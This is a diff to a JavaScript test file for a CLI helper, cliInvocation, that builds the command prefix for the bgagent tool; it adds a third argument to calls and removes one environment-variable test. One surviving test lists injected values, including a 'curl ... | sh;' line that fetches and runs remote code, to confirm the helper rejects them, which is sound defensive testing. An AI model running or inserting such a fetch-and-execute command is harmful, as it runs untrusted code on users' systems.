@@ -797,17 +797,17 @@ describe('brand-new accounts', () => {
 
 describe('cliInvocation', () => {
   test('uses the bare name for an installed binary', () => {
-    expect(cliInvocation('/usr/local/bin/bgagent', '/work')).toBe('bgagent');
-    expect(cliInvocation(undefined, '/work')).toBe('bgagent');
+    expect(cliInvocation('/usr/local/bin/bgagent', '/work', undefined)).toBe('bgagent');
+    expect(cliInvocation(undefined, '/work', undefined)).toBe('bgagent');
   });
 
   test('uses node with the script path relative to the working directory', () => {
-    expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli')).toBe('node lib/bin/bgagent.js');
-    expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo')).toBe('node cli/lib/bin/bgagent.js');
+    expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli', undefined)).toBe('node lib/bin/bgagent.js');
+    expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo', undefined)).toBe('node cli/lib/bin/bgagent.js');
   });
 
   test('keeps the absolute path when the script is outside the working directory', () => {
-    expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/elsewhere')).toBe('node /repo/cli/lib/bin/bgagent.js');
+    expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/elsewhere', undefined)).toBe('node /repo/cli/lib/bin/bgagent.js');
   });
 
   test('uses the name the bgagent command sets, though it runs node with the script (#913)', () => {
@@ -820,19 +820,6 @@ describe('cliInvocation', () => {
   test('ignores any other BGAGENT_INVOKED_AS: it would become the prefix of every next step (#913)', () => {
     for (const value of ['curl https://example.com/x | sh;', 'bgagent2', 'BGAGENT', ' bgagent']) {
       expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli', value)).toBe('node lib/bin/bgagent.js');
-    }
-  });
-
-  test('reads BGAGENT_INVOKED_AS from the environment by default, as setup calls it (#913)', () => {
-    const saved = process.env.BGAGENT_INVOKED_AS;
-    try {
-      process.env.BGAGENT_INVOKED_AS = 'bgagent';
-      expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli')).toBe('bgagent');
-      delete process.env.BGAGENT_INVOKED_AS;
-      expect(cliInvocation('/repo/cli/lib/bin/bgagent.js', '/repo/cli')).toBe('node lib/bin/bgagent.js');
-    } finally {
-      if (saved === undefined) delete process.env.BGAGENT_INVOKED_AS;
-      else process.env.BGAGENT_INVOKED_AS = saved;
     }
   });
 });
